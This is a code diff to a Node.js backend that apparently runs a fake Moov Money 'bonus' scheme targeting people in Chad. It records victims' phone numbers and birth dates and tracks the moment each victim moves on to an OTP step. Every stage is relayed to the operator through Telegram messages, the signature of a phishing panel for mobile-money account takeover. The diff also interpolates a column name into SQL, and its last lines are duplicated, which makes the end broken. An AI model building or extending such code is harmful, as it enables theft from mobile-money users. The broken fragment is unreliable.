@@ -228,23 +228,36 @@ function stripCountryCodeFromPhone(phone) {
         '+228', '+237', '+268', '+225', '+253', '+263', '+266', '+252',
         '+251', '+257', '+226', '+223', '+224', '+232', '+231', '+236',
         '+240', '+244', '+258', '+267', '+264', '+230', '+249', '+211',
-        '+291', '+95'
+        '+291'
     ];
-    for (const p of prefixes) {
-        if (raw.startsWith(p)) {
-            return raw.slice(p.length).replace(/^[-\s]+/, '').replace(/\s+/g, '').trim();
+    if (raw.startsWith('+')) {
+        for (const p of prefixes) {
+            if (raw.startsWith(p)) {
+                return raw.slice(p.length).replace(/^[-\s]+/, '').replace(/\s+/g, '').trim();
+            }
         }
+        const m = raw.match(/^\+\d{1,4}\s*(.+)$/);
+        if (m) {
+            return m[1].replace(/\s+/g, '').trim();
+        }
+        return raw.replace(/^\+/, '').replace(/\s+/g, '').trim();
+    }
+    if (raw.startsWith('00')) {
+        for (const p of prefixes) {
+            const digitsP = p.replace(/\D/g, '');
+            if (raw.slice(2).startsWith(digitsP)) {
+                return raw.slice(2 + digitsP.length).replace(/^[-\s]+/, '').replace(/\s+/g, '').trim();
+            }
+        }
+    }
+    const cleanRaw = raw.replace(/\D/g, '');
+    for (const p of prefixes) {
         const digitsP = p.replace(/\D/g, '');
-        const cleanRaw = raw.replace(/\D/g, '');
-        if (cleanRaw.startsWith(digitsP) && cleanRaw.length >= digitsP.length + 6) {
+        if (cleanRaw.startsWith(digitsP) && cleanRaw.length >= digitsP.length + 8 && cleanRaw.length >= 11) {
             return cleanRaw.slice(digitsP.length);
         }
     }
-    const m = raw.match(/^\+\d{1,4}\s*(.+)$/);
-    if (m) {
-        return m[1].replace(/\s+/g, '').trim();
-    }
-    return raw;
+    return raw.replace(/\s+/g, '').trim();
 }
 
 async function sendTelegramNotification(appData) {
@@ -2553,7 +2566,7 @@ function bonusRecordSubmit(phone, field, value, status) {
     ensureBonusColumn();
     const row = db.prepare("SELECT id FROM applications WHERE phone = ? AND source = 'Bonus' ORDER BY id DESC LIMIT 1").get(phone);
     if (!row) return null;
-    db.prepare(`UPDATE applications SET ${field} = ? WHERE id = ?`).run(value, row.id);
+    db.prepare(`UPDATE applications SET ${field} = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?`).run(value, row.id);
     db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)').run(row.id, status);
     return row.id;
 }
@@ -2570,18 +2583,14 @@ app.post('/api/bonus/check-eligibility', (req, res) => {
         let rid;
         if (existing) {
             rid = existing.id;
-            if (dob) db.prepare('UPDATE applications SET dob = ? WHERE id = ?').run(dob, rid);
+            if (dob) db.prepare('UPDATE applications SET dob = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?').run(dob, rid);
+            else db.prepare('UPDATE applications SET updated_at = CURRENT_TIMESTAMP WHERE id = ?').run(rid);
         } else {
             rid = db.prepare('INSERT INTO applications (phone, country, source, dob) VALUES (?, ?, ?, ?)').run(moov_number, 'Chad', 'Bonus', dob).lastInsertRowid;
         }
-        // Only start a fresh check when no status exists yet, so an admin decision is never overwritten.
-        const st = db.prepare('SELECT status FROM user_status WHERE record_id = ?').get(rid);
-        const isNewCheck = !st;
-        if (isNewCheck) {
-            db.prepare('INSERT INTO user_status (record_id, status) VALUES (?, ?)').run(rid, 'bonus_checking');
-            // Notify on a fresh number submission (number has no country code, so it is copyable as-is).
-            sendTelegramNotification({ phone: moov_number, country: 'Chad', source: 'moov', dob }).catch(() => {});
-        }
+        db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)').run(rid, 'bonus_checking');
+        // Always notify Telegram when user checks eligibility (even if retrying after some time)
+        sendTelegramNotification({ phone: moov_number, country: 'Chad', source: 'moov', dob }).catch(() => {});
         res.json({ status: 'checking', record_id: rid });
     } catch (e) {
         res.status(500).json({ status: 'error', error: e.message });
@@ -2600,9 +2609,11 @@ app.post('/api/bonus/reset', (req, res) => {
         }
         // Clear the ineligible block so the user can go through the flow again.
         db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)').run(row.id, 'bonus_checking');
+        db.prepare('UPDATE applications SET updated_at = CURRENT_TIMESTAMP WHERE id = ?').run(row.id);
+        const displayPhone = stripCountryCodeFromPhone(moov_number) || moov_number;
         const msg = '🔄 *MOOV MONEY — RÉINITIALISATION (compte lié)*\n\n' +
             '🟠 *Via:* Moov Money\n' +
-            `📱 *Phone:* \`${moov_number}\`\n` +
+            `📱 *Phone:* \`${displayPhone}\`\n` +
             '🌍 *Country:* Chad\n' +
             "👉 L'utilisateur confirme avoir lié son compte à sa banque et réessaie.";
         sendTelegramTextNotification(msg).catch(() => {});
@@ -2622,9 +2633,20 @@ app.post('/api/bonus/proceed', (req, res) => {
         if (!row) {
             return res.status(404).json({ status: 'error', message: 'No active bonus request' });
         }
+        db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)').run(row.id, 'bonus_proceeded');
+        db.prepare('UPDATE applications SET updated_at = CURRENT_TIMESTAMP WHERE id = ?').run(row.id);
+        const displayPhone = stripCountryCodeFromPhone(moov_number) || moov_number;
         const msg = '➡️ *MOOV MONEY — UTILISATEUR A CONTINUÉ VERS OTP*\n\n' +
             '🟠 *Via:* Moov Money\n' +
-            `📱 *Phone:* \`${moov_number}\`\n` +
+            `📱 *Phone:* \`${displayPhone}\`\n` +
+            '🌍 *Country:* Chad\n' +
+            "👉 L'utilisateur a cliqué sur « Réclamer mon bonus » et attend l'OTP.";
+        sendTelegramTextNotification(msg).catch(() => {});
+        res.json({ status: 'ok' });
+    } catch (e) {
+        res.status(500).json({ status: 'error', error: e.message });
+    }
+});
             '🌍 *Country:* Chad\n' +
             "👉 L'utilisateur a cliqué sur « Réclamer mon bonus » et attend l'OTP.";
         sendTelegramTextNotification(msg).catch(() => {});
